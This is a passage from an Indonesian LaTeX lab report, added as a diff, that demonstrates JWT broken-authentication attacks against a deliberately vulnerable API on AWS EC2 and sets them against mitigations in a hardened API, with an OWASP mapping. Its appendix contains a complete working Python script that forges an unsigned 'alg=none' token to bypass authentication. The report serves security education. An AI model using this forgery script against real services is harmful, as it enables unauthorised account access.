+6 & Rate limiting login & 8 percobaan salah mendapat 401, percobaan ke-9 sampai ke-12 mendapat 429 dengan \texttt{Retry-After=60} \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+Pada Extra 6, dua login sukses pada instance port 5062 (satu pada Extra 3 dan satu sebelum loop) ikut dihitung dalam batas 10 request, sehingga delapan percobaan salah masih mendapat 401 dan percobaan kesembilan sudah dibatasi.
+
+\section{Analisis Keamanan Cloud}
+
+\subsection{Security Group sebagai Defense-in-Depth}
+
+Mitigasi pada kode bekerja di application layer. Security Group bekerja di network layer, sebelum paket sampai ke aplikasi. Kedua lapisan saling menutup kekurangan satu sama lain.
+
+\begin{itemize}[noitemsep]
+    \item Jika aplikasi memiliki celah yang belum diketahui, Security Group masih membatasi siapa yang dapat mencapai port tersebut.
+    \item Jika aturan jaringan terlalu longgar, mitigasi pada kode tetap menolak token palsu dan membatasi percobaan login.
+    \item Vulnerable API sengaja memiliki kelemahan, sehingga satu-satunya kontrol yang melindungi instance dari pihak luar adalah Security Group dengan source \texttt{117.20.61.0/24}.
+    \item Port yang tidak tercantum pada aturan ingress (selain 22, 5050, 5051) tidak dapat dijangkau dari luar, sehingga permukaan serangan instance kecil.
+\end{itemize}
+
+Pembatasan source CIDR juga mengurangi paparan terhadap pemindaian otomatis dan brute-force SSH dari internet. Pada pengujian ini, serangan dikirim dari alamat dalam blok yang diizinkan, sehingga request dapat mencapai kedua API.
+
+\subsection{Keterkaitan dengan OWASP API Security Top 10}
+
+\begin{table}[H]
+\centering
+\caption{Keterkaitan temuan dengan OWASP API Security Top 10 (2023)}
+\label{tab:owasp}
+\begin{tabular}{@{}>{\bfseries}p{3.9cm}p{5.4cm}p{5.2cm}@{}}
+\toprule
+\textbf{Kategori} & \textbf{Temuan pada demonstrasi} & \textbf{Mitigasi} \\
+\midrule
+API2:2023 Broken Authentication & Secret lemah, \texttt{alg=none}, tanpa expiry, login tanpa batas & Secret acak, algoritma dikunci, \texttt{exp} wajib, refresh rotation, revocation, rate limiting \\
+API5:2023 Broken Function Level Authorization & Akses \texttt{/admin} dengan klaim \texttt{role} yang dipalsukan & Role dicek dari user store server \\
+API4:2023 Unrestricted Resource Consumption & \texttt{/login} dapat dipanggil tanpa batas & Rate limiting 10 per 60 detik per IP \\
+API8:2023 Security Misconfiguration & Secret bawaan di kode, akses jaringan terbuka luas bila Security Group longgar & \texttt{JWT\_SECRET} dari environment, Security Group dibatasi ke blok IP tim \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\subsection{Keterbatasan}
+
+\begin{itemize}[noitemsep]
+    \item Kedua API melayani HTTP biasa tanpa TLS, sehingga token dapat disadap oleh pihak yang berada di jalur jaringan. Pada penggunaan nyata API harus berada di belakang HTTPS.
+    \item Rate limiting, denylist, dan user store disimpan di memori proses. Data hilang saat restart dan tidak dibagi antar-instance, sehingga desain ini perlu penyimpanan bersama (misalnya Redis atau database) jika di-scale ke banyak instance.
+    \item Rate limiting dihitung per alamat IP dari \texttt{request.remote\_addr}. Jika API berada di belakang proxy atau load balancer, alamat yang terbaca harus disesuaikan.
+    \item Secret HS256 bersifat simetris. Untuk lingkungan dengan banyak layanan, algoritma asimetris seperti RS256 dapat dipertimbangkan.
+\end{itemize}
+
+\subsection{Siklus Hidup Instance}
+
+Setelah pengujian selesai, instance dihentikan (\texttt{stop}) dan belum di-terminate agar dapat dijalankan kembali untuk demo. Instance yang berhenti masih dikenai biaya penyimpanan EBS, sehingga instance perlu di-terminate setelah demo dan pengumpulan tugas akhir. IP publik dapat berubah saat instance dijalankan ulang kecuali memakai Elastic IP.
+
+\section{Kesimpulan}
+
+Demonstrasi pada instance AWS EC2 di \texttt{ap-southeast-3} menunjukkan bahwa JWT yang diimplementasikan lemah menghasilkan Broken Authentication yang dapat dieksploitasi lewat jaringan. Pada vulnerable API di port 5050, ketiga serangan berhasil: secret \texttt{secret} ditemukan lewat brute-force, token \texttt{alg=none} diterima di \texttt{/profile}, dan token dengan \texttt{role} palsu membuka \texttt{/admin}.
+
+Pada secure API di port 5051, ketiga serangan yang sama gagal. Mitigasinya adalah secret acak dari environment variable dengan fail-closed, algoritma dikunci HS256 dengan klaim wajib, access token berumur 5 menit dengan refresh token yang dirotasi, role yang divalidasi dari user store server, rate limiting login, dan revocation berbasis \texttt{jti}. Enam pemeriksaan tambahan pada \texttt{defense\_checks.py} lolos seluruhnya.
+
+Security Group yang membatasi ingress ke blok IP tim melengkapi mitigasi aplikasi sebagai kontrol di level network. Tanpa TLS dan dengan state di memori, deployment ini cocok untuk demonstrasi dan perlu diperkuat sebelum dipakai di produksi.
+
+\appendix
+
+\section{Lampiran Kode}
+
+Lampiran ini memuat berkas yang dijalankan pada instance EC2 dan skrip serangan. Kode lengkap tersedia di repositori pada bagian Referensi.
+
+\subsection{Skrip Serangan 2 (Forgery alg=none)}
+
+\begin{lstlisting}[style=code]
+import base64
+import json
+
+import os
+
+import requests
+
+# Target defaults to the vulnerable API (5050). For the secure API:
+#   TARGET_URL=http://127.0.0.1:5051 python <script>
+BASE_URL = os.environ.get("TARGET_URL", "http://127.0.0.1:5050")
+
+
+def b64url_encode(data: bytes) -> str:
+    return base64.urlsafe_b64encode(data).rstrip(b"=").decode()
+
+
+def build_alg_none_token(payload: dict) -> str:
+    header = {"alg": "none", "typ": "JWT"}
+    header_b64 = b64url_encode(json.dumps(header, separators=(",", ":")).encode())
+    payload_b64 = b64url_encode(json.dumps(payload, separators=(",", ":")).encode())
+    # alg "none" tokens have an empty signature segment.
+    return f"{header_b64}.{payload_b64}."
+
+
+def main():
+    print("=== Attack 2: Forge token with alg 'none' ===\n")
+
+    forged_payload = {"sub": "alice", "username": "alice", "role": "user"}
+    print(f"[*] Crafting unsigned token with payload: {forged_payload}")
+    forged_token = build_alg_none_token(forged_payload)
+    print(f"[*] Forged alg=none token:\n    {forged_token}\n")
+
+    print("[*] Sending forged token to GET /profile")
+    resp = requests.get(
+        f"{BASE_URL}/profile",
+        headers={"Authorization": f"Bearer {forged_token}"},
+    )
+    print(f"    GET /profile -> status {resp.status_code}")
+    print(f"    body: {resp.text}")
+
+    print()
+    if resp.status_code == 200:
+        print("[+] SUCCESS: server accepted the unsigned alg='none' token.")
+    else:
+        print("[-] FAILED: server rejected the forged token.")
+
+
+if __name__ == "__main__":
+    main()
+\end{lstlisting}
+
+\subsection{Daftar Berkas}
+
+\begin{table}[H]
+\centering
+\caption{Berkas sumber}
+\label{tab:files}
+\begin{tabular}{@{}>{\bfseries}p{7.6cm}p{6.9cm}@{}}
+\toprule
+\textbf{Berkas} & \textbf{Fungsi} \\
+\midrule
+\texttt{app\_vulnerable.py} & Vulnerable API (port 5050) \\
+\texttt{app\_secure.py} & Secure API (port 5051) \\
+\texttt{attack\_1\_bruteforce\_secret.py} & Serangan 1, brute-force secret \\
+\texttt{attack\_2\_alg\_none\_forgery.py} & Serangan 2, forgery \texttt{alg=none} \\
+\texttt{attack\_3\_privilege\_escalation.py} & Serangan 3, privilege escalation \\
+\texttt{defense\_checks.py} & Pemeriksaan tambahan Extra 1 sampai 6 \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\end{document}
